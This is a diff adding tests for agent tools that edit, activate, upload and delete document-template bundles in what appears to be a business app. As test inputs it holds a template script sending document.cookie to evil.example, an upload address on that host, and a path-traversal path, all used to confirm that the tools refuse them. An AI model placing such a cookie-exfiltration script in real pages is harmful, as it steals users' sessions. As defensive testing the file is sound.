@@ -16,7 +16,9 @@ import type { FilesDb } from '../src/plugins/files/types';
 import { allBases, type InstalledPlugin } from '../src/plugins/installed';
 import { existsSync, readFileSync, readdirSync } from 'node:fs';
 import { lineDiff, parseSkillMarkdown, saveSkill, skillMarkdown } from '../src/skills';
-import { agentContext, eventsFor, mcpHandlerFor, protectedResourceMetadata } from '../src/agent/http';
+import { agentContext, eventsFor, mcpHandlerFor, protectedResourceMetadata, type AskPdf } from '../src/agent/http';
+import { handlePdfRequest } from '../src/documents/server/http';
+import { packZip } from '../src/documents/kit/zip';
 import type { AgentContext } from '../src/agent/sdk';
 import { adminOnly, AdminOnlyRefused, DatabaseNeedsUpdate, diffRecords, writeChanges, type AnyDb, type Changes } from '../src/records';
 import { describeChange, recordChanges } from '../src/core/history/describe';
@@ -56,7 +58,7 @@ const check = (ok: unknown, what: string) => {
  * go straight back into `store.db`.
  */
 type Store = { db: Db; rpcs?: { fn: string; args?: Record<string, unknown> }[]; cloud?: FakeSupabase };
-type ConnectOptions = { user?: AgentContext['user']; modern?: boolean; elicit?: 'accept' | 'decline'; asked?: string[]; bus?: ServerEventBus; onToolsChanged?: (names: string[]) => void };
+type ConnectOptions = { user?: AgentContext['user']; ask?: AskPdf; modern?: boolean; elicit?: 'accept' | 'decline'; asked?: string[]; bus?: ServerEventBus; onToolsChanged?: (names: string[]) => void };
 
 const USER = { email: 'dana@example.com', name: 'Dana Cole' };
 const fakeRpc = (store: Store) => (fn: string, args?: Record<string, unknown>) => {
@@ -89,7 +91,7 @@ async function cloudStore(db: Db): Promise<Store> {
 
 async function connect(store: Store, o: ConnectOptions = {}) {
   const ctx = async (): Promise<AgentContext> => {
-    if (store.cloud) return agentContext(store.cloud.client, { id: 'c1', name: store.db.companyName }, o.user ?? USER);
+    if (store.cloud) return agentContext(store.cloud.client, { id: 'c1', name: store.db.companyName }, o.user ?? USER, o.ask);
     return {
       db: store.db,
       plugins: activeOf(allBases(PLUGIN_BASES, store.db), normalizeChoices(store.db.plugins)),
@@ -1662,6 +1664,107 @@ check(!noBudgets.includes('job_billing'), 'Budgets off: Invoices (which needs it
   check(!prop.error && s2.db.pluginProposals?.[0]?.id === 'acme.equipment' && s2.db.pluginProposals[0].proposedBy === "Dana Cole's agent", 'propose_plugin saves a proposal for an admin to review');
   check(!(s2.db.installedPlugins ?? []).some((r) => r.id === 'acme.equipment'), 'a proposal is not installed');
   check((await call(c3, 'propose_plugin', { id: 'x.y', name: 'Bad', description: '', code: 'console.log(1)', note: '' })).error !== '', 'propose_plugin refuses code without a default export');
+}
+
+// ── Agents edit the document templates (src/plugins/documents/bundle-tools.ts, the PDF function's src/documents/server/bundle.ts) ──
+{
+  const st = await cloudStore({ ...store.db, plugins: undefined });
+  const fake = st.cloud!;
+  fake.companies = [{ id: 'c1', name: st.db.companyName, created_at: '2026-11-01' }];
+  // the PDF function, run in this process as the agent server asks it: as the signed-in person, on the same database
+  const pdfCalls: string[] = [];
+  const ask: AskPdf = async (body) => {
+    pdfCalls.push(Object.keys(body).join());
+    const res = await handlePdfRequest(new Request('http://app.test/api/pdf', { method: 'POST', headers: { authorization: 'Bearer t', 'content-type': 'application/json' }, body: JSON.stringify(body) }),
+      { supabaseUrl: 'http://supabase.test', supabaseKey: 'k' }, async () => ({ sb: fake.client, claims: { sub: 'u-dana', email: USER.email, user_metadata: { full_name: USER.name } } }));
+    const out = await res.json();
+    if (!res.ok) throw new Error(out.error_description);
+    return out;
+  };
+  const c = await connect(st, { ask });
+  const offered = (await c.listTools()).tools;
+  const BUNDLE_TOOLS = ['list_bundle_files', 'read_bundle_file', 'write_bundle_file', 'preview_bundle', 'activate_bundle', 'reset_bundle', 'delete_bundle_version', 'download_bundle', 'upload_bundle'];
+  check(BUNDLE_TOOLS.every((n) => offered.some((t) => t.name === n)), 'agents are offered the document template tools');
+  check(offered.filter((t) => ['activate_bundle', 'reset_bundle', 'delete_bundle_version'].includes(t.name)).every((t) => t.annotations?.destructiveHint) && offered.find((t) => t.name === 'preview_bundle')?.annotations?.readOnlyHint, 'activating, going back to Standard and deleting may ask first; previewing is read-only');
+  const skill = await call(c, 'read_skill', { name: 'designing-documents' });
+  check(/GUIDE\.md/.test(skill.data?.markdown) && /delete_bundle_version/.test(skill.data.markdown) && /ask before activate_bundle/.test(skill.data.markdown), 'the designing-documents skill gives the working loop, starting from GUIDE.md and ending by deleting abandoned drafts');
+
+  const listed = await call(c, 'list_bundle_files', {});
+  check(listed.data?.showing === 'Standard' && listed.data.files.some((f: { path: string }) => f.path === 'theme/style.css') && listed.data.versions.length === st.db.documentBundles.length, `with no version active, list_bundle_files shows Standard's ${listed.data?.files?.length} files and the ${st.db.documentBundles.length} version(s) there are`);
+  const css = (await call(c, 'read_bundle_file', { path: 'theme/style.css' })).data?.text as string;
+  const guideText = (await call(c, 'read_bundle_file', { path: 'GUIDE.md' })).data?.text as string;
+  check(css?.includes('.bd-company') && /## Rules/.test(guideText) && /## Every key/.test(guideText), "read_bundle_file reads Standard's stylesheet, and GUIDE.md is the kit's guide");
+  check((await call(c, 'read_bundle_file', { path: '../other-company/x' })).error.includes("isn't a path in the kit"), 'a path that leaves the kit is refused');
+
+  // a draft from Standard with one colour changed: kept, not active
+  const first = Math.max(0, ...st.db.documentBundles.map((v) => v.number)) + 1;
+  const one = await call(c, 'write_bundle_file', { from: 'standard', path: 'theme/style.css', text: `${css}\n.bd-company { color: rgb(200, 30, 120); }\n`, note: 'Pink name' });
+  const v1 = st.db.documentBundles.find((v) => v.number === first);
+  check(!one.error && one.data.version === first && one.data.canBeUsed && v1?.note === 'Pink name' && v1.createdBy === st.db.team[0].id && !st.db.documentBundle, `write_bundle_file keeps version ${first} as a draft, made by Dana, and nothing is active (${one.error})`);
+  check(fake.history.some((h) => h.description === `Edited theme/style.css in document templates: version ${first}` && h.context?.tool === 'write_bundle_file'), `history says "Edited theme/style.css in document templates: version ${first}", by write_bundle_file`);
+  const filesBefore = st.db.bundleFiles.length;
+
+  // activating asks first, naming the version and who made it
+  const asked = await call(c, 'activate_bundle', { version: first });
+  check(asked.data?.needsConfirmation && new RegExp(`version ${first} \\("Pink name", made by Dana Cole on \\d{4}-\\d{2}-\\d{2}\\)`).test(asked.data.change) && /every PDF/.test(asked.data.change) && !st.db.documentBundle, `activate_bundle asks first: "${asked.data?.change}"`);
+  check(!(await call(c, 'activate_bundle', { version: first, confirmed: true })).error && st.db.documentBundle === v1!.id, `confirmed, version ${first} is active`);
+
+  // writing to the active version is refused: a write from it is a new draft, and the active version stays exactly as it was
+  const activeFiles = JSON.stringify(st.db.documentBundles.find((v) => v.id === st.db.documentBundle)!.files);
+  const two = await call(c, 'write_bundle_file', { path: 'documents/document.mustache', text: (await call(c, 'read_bundle_file', { path: 'documents/document.mustache' })).data.text.replace('<article', '<article data-v2'), note: 'v2' });
+  check(!two.error && two.data?.version === first + 1 && st.db.documentBundle === v1!.id && JSON.stringify(st.db.documentBundles.find((v) => v.id === v1!.id)!.files) === activeFiles && st.db.documentBundles.find((v) => v.number === first + 1)?.from === v1!.id,
+    `writing to the active version is refused by construction: write_bundle_file from it makes version ${first + 1} (from ${first}), and version ${first} stays active with the same files`);
+  check(st.db.bundleFiles.length === filesBefore + 1, 'the new draft adds one file record: the rest are shared with the version it came from');
+
+  // a <script>: kept as a draft with the problem reported, and it can't be activated or previewed
+  const script = await call(c, 'write_bundle_file', { from: first + 1, path: 'documents/document.mustache', text: '<article class="budget-doc">{{name}}<script>fetch("https://evil.example/" + document.cookie)</script></article>\n' });
+  const n3 = first + 2;
+  check(script.data?.version === n3 && script.data.canBeUsed === false && script.data.problems.some((p: string) => /<script>/.test(p) && !p.startsWith('Note')) && st.db.documentBundles.some((v) => v.number === n3), `a write with a <script> is stored as a draft with the problem reported ("${script.data?.problems?.[0]}")`);
+  const refusedActivate = await call(c, 'activate_bundle', { version: n3, confirmed: true });
+  check(refusedActivate.error.includes(`Version ${n3} can't be used`) && /<script>/.test(refusedActivate.error) && st.db.documentBundle === v1!.id, `and it can't be activated: "${refusedActivate.error.slice(0, 90)}…"`);
+  const refusedPreview = await call(c, 'preview_bundle', { version: n3, on: { kind: 'invoice', id: st.db.invoices[0].number } });
+  check(refusedPreview.error.includes(`Version ${n3} can't be drawn`), 'nor previewed: the preview says why rather than drawing Standard');
+  check((await call(c, 'preview_bundle', { version: first + 1, part: 'layout:proposal', on: { kind: 'invoice', id: st.db.invoices[0].number } })).error.includes("Layouts can't be previewed yet"), 'asked for a layout, the preview says layouts can\'t be previewed yet');
+  check((await call(c, 'write_bundle_file', { path: 'samples/invoice/x.json', text: '{}' })).error.includes("isn't part of the templates") && (await call(c, 'write_bundle_file', { path: 'notes.txt', text: 'x' })).error.includes("doesn't use notes.txt"), "the kit's own files and files BuildTrack doesn't use can't be written");
+
+  // deleting: your own draft at once; never the active one; someone else's asks first
+  const del = await call(c, 'delete_bundle_version', { version: n3 });
+  check(!del.error && del.data?.deleted === n3 && !st.db.documentBundles.some((v) => v.number === n3) && fake.history.some((h) => h.description === `Deleted document templates version ${n3}`), 'delete_bundle_version deletes your own draft without asking');
+  check((await call(c, 'delete_bundle_version', { version: first, confirmed: true })).error.includes('is active') && st.db.documentBundles.some((v) => v.number === first), 'the active version is never deleted');
+  const theirs = await call(c, 'write_bundle_file', { from: first + 1, path: 'pages/terms.md', text: 'Our terms.\n' });
+  const v4 = st.db.documentBundles.find((v) => v.number === theirs.data?.version)!;
+  await writeChanges(fake.client, 'c1', diffRecords(st.db as unknown as AnyDb, { ...st.db, documentBundles: st.db.documentBundles.map((v) => (v.id === v4.id ? { ...v, createdBy: st.db.team[1].id } : v)) } as unknown as AnyDb, new Map(), 'test'), { id: 'other', description: 'Made by another member' });
+  const askDel = await call(c, 'delete_bundle_version', { version: v4.number });
+  check(askDel.data?.needsConfirmation && askDel.data.change.includes(`made by ${st.db.team[1].name}`) && st.db.documentBundles.some((v) => v.id === v4.id), `someone else's version asks first: "${askDel.data?.change}"`);
+  await call(c, 'delete_bundle_version', { version: v4.number, confirmed: true });
+
+  // a member: the database refuses the activation, and the tool says the database's reason
+  fake.refuse = adminOnly;
+  const member = await call(c, 'activate_bundle', { version: first + 1, confirmed: true });
+  check(member.error.includes('Only owners and admins') && member.error.includes('row-level security') && st.db.documentBundle === v1!.id, `a member's activate_bundle fails with the database's reason: "${member.error}"`);
+  check((await call(c, 'reset_bundle', { confirmed: true })).error.includes('Only owners and admins') && st.db.documentBundle === v1!.id, 'and so does reset_bundle');
+  fake.refuse = () => false;
+
+  // download, then upload the same kit by its file in the company's folder: the same version, nothing new kept
+  const kit = await call(c, 'download_bundle', { version: first });
+  const stored = fake.objects.get(`files/c1/${kit.data?.file}`);
+  check(kit.data?.version === first && /^kit-[0-9a-f]{64}\.zip$/.test(kit.data.file) && stored?.contentType === 'application/zip' && new URL(kit.data.url).searchParams.get('download') === kit.data.name, `download_bundle stores version ${first}'s kit as ${kit.data?.file} and links to it`);
+  const versionsBefore = st.db.documentBundles.length;
+  const again = await call(c, 'upload_bundle', { file: kit.data.file });
+  check(again.data?.version === first && again.data.existing === true && st.db.documentBundles.length === versionsBefore, `upload_bundle of that file is version ${first} again: nothing new is kept`);
+  const b64 = Buffer.from(stored!.bytes).toString('base64');
+  const edited = await call(c, 'upload_bundle', { base64: b64, note: 'Same kit, as base64' });
+  check(edited.data?.version === first && edited.data.existing, 'the same zip sent as base64 reads the same');
+  check((await call(c, 'upload_bundle', { file: 'c2/kit.zip' })).error.includes("isn't the name of a file") && (await call(c, 'upload_bundle', { file: 'https://evil.example/kit.zip' })).error.includes("isn't the name of a file"), "upload_bundle fetches only a file in this company's folder, by name, never an address");
+  const evil = packZip({ 'kit/documents/document.mustache': '<article>{{name}}<script>alert(1)</script></article>\n', 'kit/theme/style.css': 'body {}\n' });
+  const refusedUpload = await call(c, 'upload_bundle', { base64: Buffer.from(evil).toString('base64') });
+  check(refusedUpload.error.includes("wasn't kept") && /<script>/.test(refusedUpload.error) && st.db.documentBundles.length === versionsBefore, 'an uploaded kit with a <script> is refused as Settings refuses it, and nothing is kept');
+  check((await call(c, 'upload_bundle', { base64: 'A'.repeat(3_000_000) })).error.includes('at most 2 MB'), 'a zip over 2 MB sent in the call is refused before it is read');
+
+  // back to Standard
+  const reset = await call(c, 'reset_bundle', {});
+  check(reset.data?.needsConfirmation && (await call(c, 'reset_bundle', { confirmed: true })).data?.active === 'Standard' && !st.db.documentBundle, 'reset_bundle asks first, then documents use Standard');
+  check(pdfCalls.every((k) => k === 'templates' || k === 'preview,as'), 'every piece of template work went to the PDF function as { templates } or { preview }');
 }
 
 // ── The current protocol (2026-07-28) as well as the older one used above ─────────────────
